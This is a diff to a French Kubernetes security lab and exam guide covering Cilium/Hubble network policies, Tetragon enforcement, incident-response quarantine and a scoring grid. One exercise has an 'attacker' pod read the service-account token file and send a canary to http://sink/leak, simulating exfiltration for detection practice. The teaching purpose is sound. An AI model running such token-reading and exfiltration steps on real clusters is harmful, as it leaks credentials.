@@ -739,6 +739,7 @@ spec:
 ```
 
 ```bash
+# Enregistrez la politique api-allow-get-root ci-dessus dans /tmp/api-allow-get-root.yaml
 kubectl -n lab apply -f /tmp/api-allow-get-root.yaml
 kubectl -n lab exec client -- curl -s -o /dev/null -w 'GET_root=%{http_code}\n' http://api/
 kubectl -n lab exec client -- curl -s -o /dev/null -w 'GET_admin=%{http_code}\n' http://api/admin
@@ -781,6 +782,7 @@ spec:
 ```
 
 ```bash
+# Enregistrez la politique client-egress-dns ci-dessus dans /tmp/client-egress-dns.yaml
 kubectl -n lab apply -f /tmp/client-egress-dns.yaml
 kubectl -n lab exec client -- nslookup api.lab.svc.cluster.local
 kubectl -n lab exec client -- nslookup example.com || echo "DNS externe refuse (code=$?)"
@@ -812,7 +814,7 @@ kubectl -n lab delete namespace lab --ignore-not-found
 helm uninstall cilium -n kube-system
 kill %1 2>/dev/null || true
 kind delete cluster --name lab-cilium
-rm -f /tmp/lab-cilium-kind.yaml /tmp/api-allow-get-root.yaml /tmp/client-egress-dns.yaml
+rm -f /tmp/lab-cilium-kind.yaml /tmp/api-allow-client.yaml /tmp/api-allow-get-root.yaml /tmp/client-egress-dns.yaml
 ```
 
 Erreurs fréquentes : oublier `disableDefaultCNI` (deux CNI concurrents), tester avec une connexion déjà ouverte, croire qu'un `404` prouve le blocage L7, ignorer le cache DNS, oublier que les politiques se cumulent, ou oublier le port-forward Hubble. Critères de réussite : Cilium/Hubble prêts ; client autorisé et intrus refusé avec preuve `DROPPED` ; GET `/` 200, GET `/admin` et POST `/` 403 ; DNS interne autorisé et externe refusé ; WireGuard actif et trafic fonctionnel ; politiques retirées, port-forward arrêté et cluster supprimé.
@@ -931,7 +933,8 @@ spec:
 ```
 
 ```bash
-kubectl -n ir-lab apply -f quarantine-attacker.yaml
+# Enregistrez la politique quarantine-attacker ci-dessus dans /tmp/quarantine-attacker.yaml
+kubectl -n ir-lab apply -f /tmp/quarantine-attacker.yaml
 kubectl -n ir-lab exec attacker -- curl -s -m 3 http://c2/ || echo "egress_bloque=$?"
 kubectl -n ir-lab get pod attacker -o wide
 hubble observe --namespace ir-lab --verdict DROPPED --last 30
@@ -960,7 +963,7 @@ helm uninstall tetragon -n kube-system
 helm uninstall cilium -n kube-system
 kill %1 2>/dev/null || true
 kind delete cluster --name lab-ir
-rm -f /tmp/ir-kind.yaml /tmp/ir-falco-values.yaml
+rm -f /tmp/ir-kind.yaml /tmp/ir-falco-values.yaml /tmp/quarantine-attacker.yaml
 ```
 
 Erreurs fréquentes : supprimer le pod avant la collecte ; publier un jeton en clair ; confondre `ALLOWED` Hubble et exfiltration réussie ; oublier de hacher ; ne pas vérifier le test négatif ; quarantaine trop large ; oublier que le jeton peut rester valide après suppression du pod ou que le SA peut être utilisé ailleurs. Critères de réussite : trois sources corrélées avec pod et heure UTC ; preuves hashées ; confinement appliqué et `DROPPED` prouvé ; pod toujours `Running` ; rapport UTC/ATT&CK/remédiation ; aucun secret en clair.
@@ -1223,7 +1226,8 @@ spec:
 ```
 
 ```bash
-kubectl apply -f exam-exec-observe.yaml
+# Enregistrez la politique exam-exec-observe ci-dessus dans /tmp/exam-exec-observe.yaml
+kubectl apply -f /tmp/exam-exec-observe.yaml
 # Flux d'événements :
 kubectl exec -n kube-system ds/tetragon -c tetragon -- \
   tetra getevents -o compact --pods lab-tetragon
@@ -1259,7 +1263,8 @@ spec:
 ```
 
 ```bash
-kubectl apply -f exam-exec-enforce.yaml
+# Enregistrez la politique exam-exec-enforce ci-dessus dans /tmp/exam-exec-enforce.yaml
+kubectl apply -f /tmp/exam-exec-enforce.yaml
 kubectl -n exam-tetragon exec lab-tetragon -- /tmp/exam-deny; echo "deny_exit=$?"
 kubectl -n exam-tetragon exec lab-tetragon -- /tmp/exam-ok; echo "ok_exit=$?"
 kubectl -n exam-tetragon exec lab-tetragon -- true; echo "alive_exit=$?"
@@ -1275,6 +1280,9 @@ kubectl delete tracingpolicynamespaced exam-exec-enforce -n exam-tetragon
 # ou, selon la version/le scope :
 kubectl delete tracingpolicy exam-exec-enforce --ignore-not-found
 kubectl -n exam-tetragon exec lab-tetragon -- /tmp/exam-deny; echo "after_rollback=$?"
+# Après avoir archivé les preuves :
+kubectl delete namespace exam-tetragon --ignore-not-found
+rm -f /tmp/exam-exec-observe.yaml /tmp/exam-exec-enforce.yaml
 ```
 
 Attendu : `after_rollback=0` et le script s'exécute de nouveau ; conservez la preuve. Risques : une politique d'enforcement peut bloquer un chemin légitime si le sélecteur est trop large ; `Sigkill` n'annule pas les effets déjà produits ; une suppression de politique peut être asynchrone (attendez la disparition et testez) ; en production, le rollback doit être autorisé, journalisé et suivi d'une remédiation. Testez le voisin dans le même namespace et, si possible, dans un autre namespace, pour montrer le cloisonnement.
@@ -1362,7 +1370,8 @@ spec:
 ```
 
 ```bash
-kubectl -n exam-net apply -f exam-net-policies.yaml
+# Enregistrez les politiques app-b-allow-a et app-a-egress ci-dessus dans /tmp/exam-net-policies.yaml
+kubectl -n exam-net apply -f /tmp/exam-net-policies.yaml
 kubectl -n exam-net exec deploy/app-a -- wget -q -O /dev/null -T 5 http://app-b/; echo "a_vers_b=$?"
 kubectl -n exam-net exec deploy/app-b -- wget -q -O /dev/null -T 5 http://app-a/ \
   || echo "b_vers_a_refuse (code=$?)"
@@ -1414,8 +1423,10 @@ kubectl -n exam-net wait --for=condition=Ready pod/victim pod/sink pod/attacker 
 kubectl -n exam-net exec attacker -- sh -c '
   T=$(head -c 16 /var/run/secrets/kubernetes.io/serviceaccount/token)
   printf "token_prefix_sha256="; printf "%s" "$T" | sha256sum
-  curl -s -m 3 -o /dev/null "http://sink/leak?d=CANARI" || true
-  echo exfil_attempt=$?'
+  curl -s -m 3 -o /dev/null "http://sink/leak?d=CANARI"
+  rc=$?
+  echo exfil_attempt=$rc
+  exit 0'
 kubectl -n exam-net logs sink --tail=10
 ```
 
@@ -1478,7 +1489,8 @@ spec:
 ```
 
 ```bash
-kubectl -n exam-net apply -f quarantine-attacker.yaml
+# Enregistrez la politique quarantine-attacker ci-dessus dans /tmp/exam-quarantine-attacker.yaml
+kubectl -n exam-net apply -f /tmp/exam-quarantine-attacker.yaml
 kubectl -n exam-net exec attacker -- curl -s -m 3 -o /dev/null http://sink/ \
   || echo "egress_bloque=$?"
 kubectl -n exam-net get pod attacker -o wide
@@ -1505,6 +1517,7 @@ Le journal de décision doit contenir au minimum : heure UTC, acteur, décision,
 ```bash
 kubectl -n exam-net delete cnp quarantine-attacker
 kubectl delete namespace exam-net --ignore-not-found
+rm -f /tmp/exam-net-policies.yaml /tmp/exam-quarantine-attacker.yaml
 ```
 
 **Barème** : scénario reproductible (2), corrélation UTC sans double comptage (3), alerte priorisée et dédupliquée (2), confinement sans destruction et preuve réseau (3), collecte hashée et chronologie (2). Ne perdez pas de points pour un canari non secret ; perdez-en si un jeton réel apparaît dans le rapport, si le pod est supprimé avant collecte ou si le tableau ne distingue pas les faits.
